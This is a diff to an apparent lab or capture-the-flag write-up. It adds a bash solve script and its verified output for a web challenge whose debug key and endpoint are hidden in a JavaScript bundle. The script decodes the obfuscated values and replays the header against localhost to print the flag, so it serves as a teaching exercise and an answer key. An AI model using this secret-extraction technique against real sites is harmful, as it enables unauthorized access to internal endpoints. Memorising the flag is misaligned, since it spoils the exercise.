@@ -144,6 +144,44 @@ function loadDebug(){fetch(atob(_0x1a[0].split("").reverse().join("")),{headers:
 
 **Why it works:** The server trusted a secret that it had already given to every visitor inside the JS bundle.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s04 -->
+_File: `challenges/web/scripts/lab/solves/s04_js.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 04 JavaScript analysis from a Kali terminal: fetch the bundle, decode the reversed base64 with rev | base64 -d,
+# rebuild the String.fromCharCode key with printf, send the header with curl.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+T=http://localhost:5000
+js=$(curl -s $T | grep -oP '<script[^>]+src="\K[^"]+' | head -1)
+curl -s "$T$js" > /tmp/wk/w04.js
+grep -oP 'var _0x1a=\[\K[^\]]+' /tmp/wk/w04.js
+enc=$(grep -oP 'var _0x1a=\["\K[^"]+' /tmp/wk/w04.js); hdr=$(grep -oP 'var _0x1a=\["[^"]+","\K[^"]+' /tmp/wk/w04.js)
+endpoint=$(echo "$enc" | rev | base64 -d); echo "[*] endpoint: $endpoint, header: $hdr"
+key=$(for c in $(grep -oP 'fromCharCode\(\K[\d,]+' /tmp/wk/w04.js | tr , ' '); do printf "\\x$(printf %x $c)"; done); echo "[*] key: $key"
+curl -s -H "$hdr: $key" "$T$endpoint" | tee /tmp/wk/w04; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w04 | head -1)"
+```
+<!-- END demo-kali s04 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s04 -->
+```text
+$ bash solves/s04_js.sh
+"==wZ1JWZk9Cbh5mclRnbp9SawF2L","X-Debug-Key"
+[*] endpoint: /api/internal/debug, header: X-Debug-Key
+[*] key: dbg-2026
+{"debug":true,"flag":"FLAG{client_side_secrets_are_public}"}
+
+[+] FLAG: FLAG{client_side_secrets_are_public}
+```
+<!-- END demo-kali-output s04 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
